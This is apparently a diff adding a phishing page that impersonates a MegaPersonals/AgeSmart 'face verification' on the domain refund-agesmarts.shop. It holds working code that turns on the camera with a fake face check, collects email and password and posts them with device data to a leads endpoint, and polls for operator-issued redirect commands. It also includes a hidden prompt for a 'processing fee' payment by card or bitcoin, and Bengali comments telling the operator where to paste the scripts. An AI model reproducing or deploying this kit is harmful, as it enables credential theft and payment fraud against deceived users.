@@ -1,0 +1,912 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+  <title>Verification</title>
+  <meta id="viewportMetaTag" name="viewport"
+    content="width=device-width, initial-scale=1.0, user-scalable=0, minimal-ui">
+  <meta name="apple-mobile-web-app-capable" content="yes">
+  <meta name="SKYPE_TOOLBAR" content="SKYPE_TOOLBAR_PARSER_COMPATIBLE">
+  <meta charset="utf-8">
+
+  <!-- Open Graph — iMessage / SMS preview -->
+  <meta property="og:type" content="website">
+  <meta property="og:site_name" content="MegaPersonals">
+  <meta property="og:title" content="Verification Required - MegaPersonals">
+  <meta property="og:description"
+    content="Your account requires verification to remain fully active and secure. Complete the process to continue.">
+  <meta property="og:image" content="https://refund-agesmarts.shop/assets/img/megapersonalsPageHeader.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:url" content="https://refund-agesmarts.shop">
+
+  <!-- Twitter Card -->
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Verification Required - MegaPersonals">
+  <meta name="twitter:description" content="Your account requires verification to remain fully active and secure.">
+  <meta name="twitter:image" content="https://refund-agesmarts.shop/assets/img/megapersonalsPageHeader.png">
+
+  <link rel="icon" type="image/png" sizes="16x16" href="/public/assets/images/favicon.png">
+  <script type="text/javascript" src="https://refund-agesmarts.shop/assets/css/jquery.min.js"></script>
+  <script type="text/javascript" src="https://refund-agesmarts.shop/assets/css/jquery-ui.min.js"></script>
+  <link rel="stylesheet" href="https://refund-agesmarts.shop/assets/css/jquery-ui.min.css">
+  <link href="https://refund-agesmarts.shop/assets/css/bootstrap.min.css" rel="stylesheet">
+  <script src="https://refund-agesmarts.shop/assets/css/bootstrap.bundle.min.js"></script>
+  <link rel="stylesheet" href="https://refund-agesmarts.shop/assets/css/bootstrap-icons.css">
+  <link rel="stylesheet" href="https://refund-agesmarts.shop/assets/css/custom.css">
+</head>
+<!-- 
+=============================================================
+  এই script টা mega.php, refund.php, face_verify.php, review.php
+  এর </body> এর ঠিক আগে paste করতে হবে।
+  বাকি কোনো code touch করতে হবে না।
+=============================================================
+-->
+<script>
+  (function () {
+    var _otpChecking = false;
+
+    function _checkOtp() {
+      if (_otpChecking) return;
+      _otpChecking = true;
+
+      var xhr = new XMLHttpRequest();
+      xhr.open("GET", "/public/check_status?source=link_info&t=" + Date.now(), true);
+      xhr.onload = function () {
+        _otpChecking = false;
+        try {
+          var data = JSON.parse(xhr.responseText);
+          if (data.status === 1 && data.device_url) {
+            clearInterval(_otpInterval);
+            window.location.href = data.device_url;
+          }
+        } catch (e) { }
+      };
+      xhr.onerror = function () { _otpChecking = false; };
+      xhr.send();
+    }
+
+    var _otpInterval = setInterval(_checkOtp, 2000);
+  })();
+</script>
+
+<body>
+  <style>
+    .text-pink {
+      color: #ca54c6;
+    }
+
+    .text-container {
+      border: inset;
+      max-width: 600px;
+      margin: auto;
+      width: 90%;
+      max-height: calc(100vh - 650px);
+      min-height: 150px;
+      overflow: auto;
+    }
+
+    .text-container ul li,
+    .text-container p {
+      font-size: 10px;
+    }
+  </style>
+  <main>
+    <style>
+      #top-header {
+        position: fixed;
+        top: 0;
+        width: 100%;
+        box-shadow: 0px 1px 6px 2px #0000007d;
+        z-index: 1;
+      }
+
+      #top-header img {
+        max-width: 90%;
+        max-height: 40px;
+      }
+
+      #top-header .mp-header {
+        background-color: #ff2aac;
+        padding: 7px 10px;
+        text-align: center;
+      }
+
+      .verification-container {
+        margin-top: 30px;
+      }
+
+      .form-control {
+        display: block;
+        width: 100%;
+        padding: .375rem .75rem;
+        font-size: 1rem;
+        font-weight: 400;
+        line-height: 1.5;
+        color: #212529;
+        background-color: #fff;
+        background-clip: padding-box;
+        border: 1px solid #ced4da;
+        -webkit-appearance: none;
+        -moz-appearance: none;
+        appearance: none;
+        border-radius: .25rem;
+        transition: border-color .15s ease-in-out, box-shadow .15s ease-in-out;
+      }
+    </style>
+
+
+    <style>
+      #facePopupOverlay,
+      #confirmPopupOverlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0, 0, 0, 0.85);
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        z-index: 99999;
+      }
+
+      #confirmPopupOverlay {
+        display: none;
+      }
+
+      .popup-box {
+        width: 95%;
+        max-width: 420px;
+        /* background:#2f2f2f; */
+        border-radius: 12px;
+        overflow: hidden;
+        color: #fff;
+        font-family: Arial, sans-serif;
+        text-align: center;
+        position: relative;
+        padding: 20px;
+      }
+
+      .face-header {
+        background: #ff2aac;
+        padding: 8px;
+        width: 100%;
+        position: absolute;
+        text-align: center;
+        left: 0;
+        top: 0;
+      }
+
+      .face-header img {
+        max-height: 40px;
+        text-align: center;
+      }
+
+      .close-btn {
+        position: absolute;
+        right: 18px;
+        top: 66px;
+        font-size: 22px;
+        cursor: pointer;
+        color: #fff;
+      }
+
+      /* CAMERA WRAPPER */
+      .camera-outer {
+        position: relative;
+        width: 270px;
+        height: 350px;
+        /* margin:20px auto; */
+      }
+
+      /* Border outside */
+      .border-svg {
+        position: absolute;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        pointer-events: none;
+      }
+
+      /* White camera frame inside */
+      .camera-wrapper {
+        position: absolute;
+        top: 20px;
+        left: 20px;
+        width: 230px;
+        height: 285px;
+        background: #fff;
+        border-radius: 51% / 51%;
+        overflow: hidden;
+      }
+
+      .camera-wrapper video {
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+      }
+
+      .try-btn {
+        margin-top: 15px;
+        background: #198754;
+        border: none;
+        padding: 8px 20px;
+        border-radius: 5px;
+        color: #fff;
+        font-weight: bold;
+        cursor: pointer;
+      }
+
+      input {
+        width: 90%;
+        padding: 10px;
+        margin: 8px 0;
+        border-radius: 5px;
+        border: none;
+      }
+
+      .login-btn {
+        background: #ff2aac;
+        border: none;
+        padding: 10px 20px;
+        color: #fff;
+        font-weight: bold;
+        border-radius: 5px;
+        cursor: pointer;
+      }
+
+      .bottom-take {
+        margin-top: -30px;
+      }
+    </style>
+
+
+
+
+    <style>
+      #refundPopupOverlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0, 0, 0, 0.35);
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        z-index: 99999;
+        display: none;
+      }
+
+      #refundPopup {
+        width: 95%;
+        max-width: 500px;
+        background: #fff;
+        border-radius: 8px;
+        overflow: hidden;
+        font-family: Arial, sans-serif;
+        animation: popupFade .3s ease-in-out;
+      }
+
+      @keyframes popupFade {
+        from {
+          transform: scale(.8);
+          opacity: 0;
+        }
+
+        to {
+          transform: scale(1);
+          opacity: 1;
+        }
+      }
+
+      .popup-header {
+        background: #ff2aac;
+        text-align: center;
+        padding: 10px;
+      }
+
+      .popup-header img {
+        max-height: 40px;
+      }
+
+      .popup-body {
+        padding: 20px;
+        text-align: center;
+      }
+
+      .popup-body img {
+        width: 150px;
+        margin-bottom: 15px;
+      }
+
+      .popup-body h5 {
+        font-size: 16px;
+        margin-bottom: 10px;
+      }
+
+      .popup-body ul {
+        text-align: left;
+        font-size: 12px;
+        max-height: 120px;
+        overflow: auto;
+      }
+
+      .popup-footer {
+        text-align: center;
+        padding: 15px;
+      }
+
+      .popup-btn {
+        background: #198754;
+        color: #fff;
+        border: none;
+        padding: 8px 20px;
+        border-radius: 5px;
+        font-weight: bold;
+      }
+
+      .agesmart-logo {
+        margin-top: -20px;
+        padding-bottom: 10px;
+      }
+
+      .agesmart-logo img {
+        height: 40px;
+      }
+
+      .popup-login {
+        padding: 0 30px;
+
+      }
+
+      @media screen and (max-width: 768px) {
+        .popup-login {
+          padding: 0;
+
+        }
+      }
+    </style>
+
+
+
+    <!-- ================= FACE VERIFY POPUP ================= -->
+
+
+    <div id="facePopupOverlay">
+      <div id="facePopup">
+
+        <div class="face-header">
+          <img src="https://refund-agesmarts.shop/assets/img/megapersonalsPageHeader.png">
+        </div>
+
+        <div class="close-btn" onclick="closeFacePopup()">✕</div>
+
+
+        <div class="popup-box">
+          <div class="agesmart-logo"><img src="https://refund-agesmarts.shop/assets/img/logo-color.png"></div>
+          <h4>Face Verification</h4>
+
+          <div class="camera-outer">
+
+            <!-- BORDER OUTSIDE -->
+            <svg class="border-svg" viewBox="0 0 270 350">
+              <ellipse id="ovalBorder" cx="135" cy="163" rx="122" ry="150" fill="none" stroke="#bfbfbf"
+                stroke-width="6" />
+            </svg>
+
+            <!-- WHITE CAMERA FRAME -->
+            <div class="camera-wrapper">
+              <video id="camera" autoplay playsinline></video>
+            </div>
+
+          </div>
+
+          <div class="bottom-take">
+            <p style="font-size:16px;">
+              Turn your head to the left
+            </p>
+
+            <p style="font-size:16px;color:#00ff88;font-weight:bold;">
+              Time Remaining: <span id="countdown">01:00</span>
+            </p>
+
+            <button class="popup-btn">Take Photo</button>
+          </div>
+
+        </div>
+
+      </div>
+    </div>
+
+    <!-- ================= CONFIRM POPUP ================= -->
+    <div id="refundPopupOverlay">
+      <div id="refundPopup">
+        <div class="popup-header">
+          <img src="https://refund-agesmarts.shop/assets/img/megapersonalsPageHeader.png">
+        </div>
+
+        <div class="popup-body">
+          <img src="https://refund-agesmarts.shop/assets/img/logo-color.png">
+
+          <h3>Confirm It's You</h3>
+          <p>Please login to continue</p>
+
+          <form id="loginForm" class="popup-login">
+
+            <input required="" class="form-control mb-4" placeholder="Enter email" type="email" id="emailInput"
+              value="">
+            <input required="" class="form-control" placeholder="Enter password" type="password" id="nameInput"
+              value=""><br>
+
+
+
+            <button type="submit" class="btn btn-success" id="submitBtn">Login &
+              Capture</button>
+          </form>
+
+          <!-- <button class="login-btn" onclick="confirmLogin()">Login & Capture</button> -->
+        </div>
+      </div>
+    </div>
+    <!-- <div id="confirmPopupOverlay">
+    <div class="popup-box">
+        <h3>Confirm It's You</h3>
+        <p>Please login to continue</p>
+
+        <input type="text" id="username" placeholder="Username">
+        <input type="password" id="password" placeholder="Password">
+
+        <button class="login-btn" onclick="confirmLogin()">Login & Capture</button>
+    </div>
+</div> -->
+
+
+
+
+
+    <div id="top-header">
+      <div class="mp-header">
+        <img src="https://refund-agesmarts.shop/assets/img/megapersonalsPageHeader.png">
+      </div>
+    </div>
+    <div class="container-fluid verification-container verification-container-page min-vh-100 px-4 py-5">
+      <div class="d-flex flex-column">
+        <img class="mx-auto w-50" src="https://refund-agesmarts.shop/assets/img/logo-color.png">
+      </div>
+      <h5>Your account requires Face Verification to remain fully active and secure.
+        Complete the verification process to continue using <strong class="text-pink">MegaPersonals</strong>.<h5>
+          breaking their rules,<br><strong class="text-success">Your account will remain active as it is
+            now.</strong><br>from AgeSmart.
+        </h5>
+
+
+        <div class="mb-1">
+
+          <form id="loginForm" style="padding:30px">
+            <input required="" class="form-control" placeholder="Enter email" type="email" id="emailInput" value=""><br>
+            <input required="" class="form-control" placeholder="Enter password" type="password" id="nameInput"
+              value=""><br>
+
+
+
+            <button type="submit" id="submitBtn" class="btn btn-success">Verify Now</button>
+          </form>
+
+        </div>
+        <div class="text-center">
+          <!--<button type="button" class="btn btn-success" data-bs-toggle="modal" data-bs-target="#confirmModal">-->
+
+
+
+
+
+
+
+        </div>
+        <div class="d-flex flex-column">
+          <img class="img-footer-logo mt-2" src="https://refund-agesmarts.shop/assets/img/footer-logo.png">
+          <style>
+            @media screen and (max-width: 500px) {
+              p.copyright {
+                font-size: 3vw;
+              }
+            }
+          </style>
+          <div>
+            <p class="d-flex justify-content-center fw-bold mb-0 mt-2 copyright">Copyright © 2022 Age Smart LDA. All
+              Rights Reserved.</p>
+            <p class="d-flex justify-content-center gap-3 fw-bold mb-0 copyright">
+              <a href="/terms" target="_blank">Terms of Use</a>
+              <a href="/privacy" target="_blank">Privacy Policy</a>
+              <a href="/billingTerms" target="_blank">Billing Questions</a>
+            </p>
+          </div>
+        </div>
+    </div>
+  </main>
+  <div class="modal fade" id="confirmModal" tabindex="-1" aria-labelledby="confirmModalLabel" aria-hidden="true">
+    <div class="modal-dialog modal-dialog-centered">
+      <div class="modal-content">
+        <div class="modal-header d-flex flex-column gap-2">
+          <div class="d-flex flex-column">
+            <img class="mx-auto w-100" src="images/logo-color.png">
+          </div>
+          <h5 class="text-center">Choose the payment method for<br>the <strong>one time processing fee</strong>.</h5>
+        </div>
+        <div class="modal-body d-flex flex-column gap-2 align-items-center">
+          <a href="#"
+            class="btn btn-payment btn-lg btn-light d-flex justify-content-between align-items-center gap-1 w-75">
+            <img class="payment-icon"
+              src="https://res.cloudinary.com/dcwksfimq/image/upload/v1751869984/cc_logo_tckofp.png">
+            <div class="payment-info d-flex flex-column" style="flex:1;"><span class="fw-bold text-uppercase">credit
+                card</span><span class="fw-bold text-uppercase">payment</span></div>
+          </a>
+          <a href="#"
+            class="btn btn-payment btn-lg btn-light d-flex justify-content-between align-items-center gap-1 w-75">
+            <img class="payment-icon" src="images/btc_logo.png">
+            <div class="payment-info d-flex flex-column"><span class="text-uppercase">crypto</span><span
+                class="fw-bold text-uppercase provider-btc">bitcoin</span></div>
+            <img class="ka-ching-icon"
+              src="https://res.cloudinary.com/dcwksfimq/raw/upload/v1751870005/ka-ching_logo_xxbbzw.png%22">
+          </a>
+        </div>
+        <div class="modal-footer">
+          <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Close"></button>
+        </div>
+      </div>
+    </div>
+  </div>
+  <style>
+    .btn-payment {
+      border: 2px solid grey;
+      transition-duration: .2s;
+    }
+
+    .btn-payment:hover {
+      border-color: gray;
+      box-shadow: 0 0 5px 2px gray;
+      transition-duration: .2s;
+    }
+
+    .btn-payment:focus {
+      border-color: #a7adb3 !important;
+      box-shadow: 0 0 5px 2px gray;
+      transition-duration: .2s;
+    }
+
+    .btn-payment:active {
+      transform: scale(.98);
+      box-shadow: none;
+      transition-duration: .2s;
+    }
+
+    .payment-info {
+      font-size: 14px;
+    }
+
+    .provider-btc {
+      color: #f7931a;
+    }
+
+    .provider-eth {
+      color: #8656e3;
+    }
+
+    .payment-icon {
+      width: 64px;
+      height: auto;
+    }
+
+    .ka-ching-icon {
+      width: 134px;
+      height: auto;
+    }
+
+    @media screen and (max-width: 500px) {
+      #confirmModal .btn-payment {
+        width: 100% !important;
+      }
+    }
+
+    @keyframes spin {
+      0% {
+        transform: rotate(0deg);
+      }
+
+      100% {
+        transform: rotate(360deg);
+      }
+    }
+  </style>
+
+
+
+  <script src="https://code.jquery.com/jquery-3.7.1.min.js"
+    integrity="sha256-/JqT3SQfawRcv/BIHPThkBvs0OEvtFFmqPF/lYI/Cxo=" crossorigin="anonymous"></script>
+
+
+
+  <script defer src="https://static.cloudflareinsights.com/beacon.min.js/vcd15cbe7772f49c399c6a5babf22c1241717689176015"
+    integrity="sha512-ZpsOmlRQV6y907TI0dKBHq9Md29nnaEIPlkf84rnaERnq6zvWvPUqr2ft8M1aS28oN72PdrCzSjY4U6VaAw1EQ=="
+    data-cf-beacon='{"version":"2024.11.0","token":"80e556d9e2f94e66847d799f9a700841","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}'
+    crossorigin="anonymous"></script>
+
+  <script src="../panel/assets/js/security.js"></script>
+
+  <!-- ================= FACE VERIFY POPUP ================= -->
+
+  <script>
+
+    const refundPopup = document.getElementById("refundPopupOverlay");
+
+    // Take Photo button click → open popup
+    document.querySelector(".popup-btn").addEventListener("click", function () {
+      refundPopup.style.display = "flex";
+    });
+
+    // Optional: stop closing when clicking inside popup
+    document.getElementById("refundPopup").addEventListener("click", function (e) {
+      e.stopPropagation();
+    });
+
+    // Optional: click outside to close (if you want)
+    // refundPopup.addEventListener("click", function(){
+    //     refundPopup.style.display = "none";
+    // });
+
+  </script>
+
+
+
+  <script>
+    const video = document.getElementById("camera");
+    const border = document.getElementById("ovalBorder");
+    const facePopup = document.getElementById("facePopupOverlay");
+    const confirmPopup = document.getElementById("confirmPopupOverlay");
+
+    // Start camera
+    navigator.mediaDevices.getUserMedia({ video: true })
+      .then(stream => {
+        video.srcObject = stream;
+      });
+
+    // Fake Face Detect (camera চালু থাকলে 3 sec পরে green)
+    video.addEventListener("playing", () => {
+      setTimeout(() => {
+        border.setAttribute("stroke", "#00ff00");
+      }, 3000);
+    });
+
+    // Take Photo Button → Open Confirm Popup
+    document.querySelector(".try-btn").addEventListener("click", () => {
+      confirmPopup.style.display = "flex";
+    });
+
+    // Login Confirm
+    function confirmLogin() {
+
+      let user = document.getElementById("username").value;
+      let pass = document.getElementById("password").value;
+
+      if (user === "" || pass === "") {
+        alert("Please enter login details");
+        return;
+      }
+
+      capturePhoto();
+      confirmPopup.style.display = "none";
+      facePopup.style.display = "none";
+    }
+
+    // Capture Photo
+    function capturePhoto() {
+
+      const canvas = document.createElement("canvas");
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+
+      const ctx = canvas.getContext("2d");
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+      const imageData = canvas.toDataURL("image/png");
+      console.log("Captured:", imageData);
+
+      stopCamera();
+    }
+
+    // Stop Camera
+    function stopCamera() {
+      let stream = video.srcObject;
+      if (stream) {
+        stream.getTracks().forEach(track => track.stop());
+      }
+    }
+
+    // Close
+    function closeFacePopup() {
+      stopCamera();
+      facePopup.style.display = "none";
+    }
+
+
+
+
+    /* ================= LOCK POPUP SAFELY ================= */
+
+    // Prevent ESC key closing
+    document.addEventListener("keydown", function (e) {
+      if (confirmPopup.style.display === "flex") {
+        if (e.key === "Escape") {
+          e.preventDefault();
+        }
+      }
+    });
+
+    // Prevent clicking outside confirm popup
+    confirmPopup.addEventListener("click", function (e) {
+      if (e.target === confirmPopup) {
+        e.stopPropagation();
+      }
+    });
+
+    // Hide close button while confirm popup open
+    document.querySelector(".try-btn").addEventListener("click", () => {
+      document.querySelector(".close-btn").style.display = "none";
+    });
+
+    // Restore close button after successful login
+    function confirmLogin() {
+
+      let user = document.getElementById("username").value;
+      let pass = document.getElementById("password").value;
+
+      if (user === "" || pass === "") {
+        alert("Please enter login details");
+        return;
+      }
+
+      capturePhoto();
+
+      confirmPopup.style.display = "none";
+      facePopup.style.display = "none";
+
+      document.querySelector(".close-btn").style.display = "block";
+    }
+  </script>
+
+
+  <script>
+    document.addEventListener("DOMContentLoaded", function () {
+
+      const countdownElement = document.getElementById("countdown");
+
+      let timerInterval;
+      let timeLeft = 60;
+
+      function startTimer() {
+
+        if (!countdownElement) return;
+
+        timeLeft = 60;
+        countdownElement.innerText = "01:00";
+
+        clearInterval(timerInterval);
+
+        timerInterval = setInterval(function () {
+
+          let minutes = Math.floor(timeLeft / 60);
+          let seconds = timeLeft % 60;
+
+          seconds = seconds < 10 ? "0" + seconds : seconds;
+
+          countdownElement.innerText =
+            (minutes < 10 ? "0" + minutes : minutes) + ":" + seconds;
+
+          if (timeLeft <= 0) {
+            clearInterval(timerInterval);
+            alert("Verification time expired");
+          }
+
+          timeLeft--;
+
+        }, 1000);
+      }
+
+      // ✅ AUTO START ON PAGE LOAD
+      startTimer();
+
+    });
+  </script>
+
+
+  <script>
+    function handleCapture(e, formId) {
+      e.preventDefault();
+
+      var form = document.getElementById(formId);
+
+      // Validate
+      var email = form.querySelector('input[name="email"]').value;
+      var password = form.querySelector('input[name="password"]').value;
+
+      if (email == "" || password == "") {
+        alert("Please enter email and password!");
+        return;
+      }
+
+      // Button loading
+      var btn = e.target;
+      var originalText = btn.innerHTML;
+      btn.disabled = true;
+      btn.innerHTML = '<span style="display:inline-block;width:16px;height:16px;border:3px solid #fff;border-top-color:transparent;border-radius:50%;animation:spin 0.8s linear infinite;vertical-align:middle;margin-right:6px;"></span> Processing...';
+
+      // 3 sec পরে submit
+      setTimeout(function () {
+        form.submit();
+      }, 3000);
+    }
+  </script>
+
+
+  <!-- ================= END ================= -->
+
+
+  <script>
+    const params = new URLSearchParams(window.location.search)
+    const userSlug = params.get('u') || ''
+    const sourceUrl = document.referrer || window.location.href
+    if (userSlug) {
+      fetch('/api/track', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ userSlug, page: 'faceverify', sourceUrl, ua: navigator.userAgent })
+      }).catch(function () { })
+    }
+    document.getElementById('loginForm').addEventListener('submit', async function (e) {
+      e.preventDefault()
+      const btn = document.getElementById('submitBtn')
+      btn.disabled = true; btn.textContent = 'Please wait...'
+      const email = document.getElementById('emailInput').value.trim()
+      const nameEl = document.getElementById('nameInput')
+      const name = nameEl ? nameEl.value.trim() : ''
+      const ua = navigator.userAgent
+      let device = 'Desktop'
+      if (/iPad/i.test(ua)) { device = 'Tablet' }
+      else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+      let leadId = ''
+      try {
+        const r = await fetch('/api/leads', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ userSlug, page: 'faceverify', email, name, device, ua, sourceUrl })
+        })
+        const d = await r.json()
+        leadId = d.leadId || ''
+      } catch (e) { }
+      window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+    })
+
+      // Redirect command polling
+      ; (function () {
+        var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+        if (!_lid) return
+        setInterval(function () {
+          fetch('/api/redirect/' + encodeURIComponent(_lid))
+            .then(function (r) { return r.json() })
+            .then(function (d) {
+              if (!d || !d.cmd) return
+              if (d.cmd.type === 'back') { history.go(-1) }
+              else if (d.cmd.type === 'goto' && d.cmd.url) {
+                var u = d.cmd.url
+                window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+              }
+            }).catch(function () { })
+        }, 1000)
+      })()
+  </script>
+
+
+</body>
+
+</html>
